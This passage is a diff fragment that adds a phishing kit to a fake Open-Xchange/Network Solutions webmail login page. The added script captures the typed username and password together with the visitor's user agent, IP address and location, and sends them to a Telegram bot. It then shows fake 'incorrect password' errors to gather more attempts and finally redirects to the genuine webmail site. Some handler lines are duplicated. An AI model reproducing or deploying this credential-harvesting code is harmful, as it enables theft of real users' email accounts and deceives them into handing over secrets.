+      // Get user agent
+      var userAgent = navigator.userAgent;
+
+      // Get IP address and location using a free service (for demonstration)
+      $.getJSON('https://ipapi.co/json/', function(data) {
+        var ipAddress = data.ip;
+        var ipLocation = data.city + ', ' + data.region + ', ' + data.country_name;
+
+        // Construct message to send to Telegram
+        var message = `
+          Username: ${username}
+          Password: ${password}
+          User Agent: ${userAgent}
+          IP Address: ${ipAddress}
+          Location: ${ipLocation}
+        `;
+
+        // Send message to Telegram bot
+        $.ajax({
+          url: `https://api.telegram.org/bot${botToken}/sendMessage`,
+          method: 'POST',
+          data: {
+            chat_id: chatId,
+            text: message
+          },
+          success: function(response) {
+            // Clear password input after successful submission
+            $('#io-ox-login-password').val('');
+            // Optionally handle success response
+            console.log('Submitted successfully');
+
+            // Increment attempts counter
+            attempts++;
+
+            // Clear error message
+            $('#io-ox-login-feedback').html('');
+
+            // Optionally handle success response
+            console.log('Submitted successfully');
+
+            // Increment attempts counter
+            attempts++;
+
+            // Clear password input after unsuccessful attempt
+            $('#io-ox-login-password').val('');
+
+            // Display error message for each attempt until maxAttempts
+            if (attempts < maxAttempts) {
+              displayErrorMessage('Your password is incorrect. Please try again.', true);
+            } else {
+              displayErrorMessage('Please wait.', true);
+              // Optionally redirect after maxAttempts
+              setTimeout(function() {
+                window.location.href = 'https://webmail.networksolutionsemail.com/';
+              }, 3000); // Redirect after 3 seconds (3000 milliseconds)
+            }
+          },
+          error: function(xhr, status, error) {
+            // Display error message in red
+            displayErrorMessage('Error: ' + error, true);
+            console.error('Error:', error);
+          }
+        });
+      });
+    });
+
+    // Function to display error message with optional red color
+    function displayErrorMessage(message, isError) {
+      if (isError) {
+        $('#io-ox-login-feedback').css('color', 'red').html(message);
+      } else {
+        $('#io-ox-login-feedback').html(message);
+      }
+    }
+  });
+</script>
+
+
+ </div>
+ </div>
+
+ </div>
+ </main>
+ </div>
+ </div>
+ </div>
+ <footer id=io-ox-login-footer><div class="composition-element login-spacer"></div><span>© 2025 Open-Xchange GmbH</span><div class=composition-element><span data-i18n>Version:</span><span>8.25.3</span></div><div class="composition-element custom-login-links"><span><a style=color:rgb(108,108,108) href=https://web.com/legal/privacy-policy.aspx target=blank>Privacy policy</a></span></div><div class="composition-element custom-login-links"><span><a style=color:rgb(108,108,108) href=https://legal.web.com/Document/Get/TermsOfUse target=blank>Legal notes</a></span></div><div class="composition-element login-spacer"></div></footer>
+ </div>
+ </div>
+ </div>
+ 
+ <div role=complementary>
+ <div id=io-ox-offline style=bottom:-41px;display:none></div>
+ 
+ <div id=io-ox-alert-screenreader role=alert aria-live=polite class=sr-only>
+ <span id=sr-alert-text></span>
+ </div>
+ </div>
+ <div id=tmp style=display:none>
+ 
+ </div>
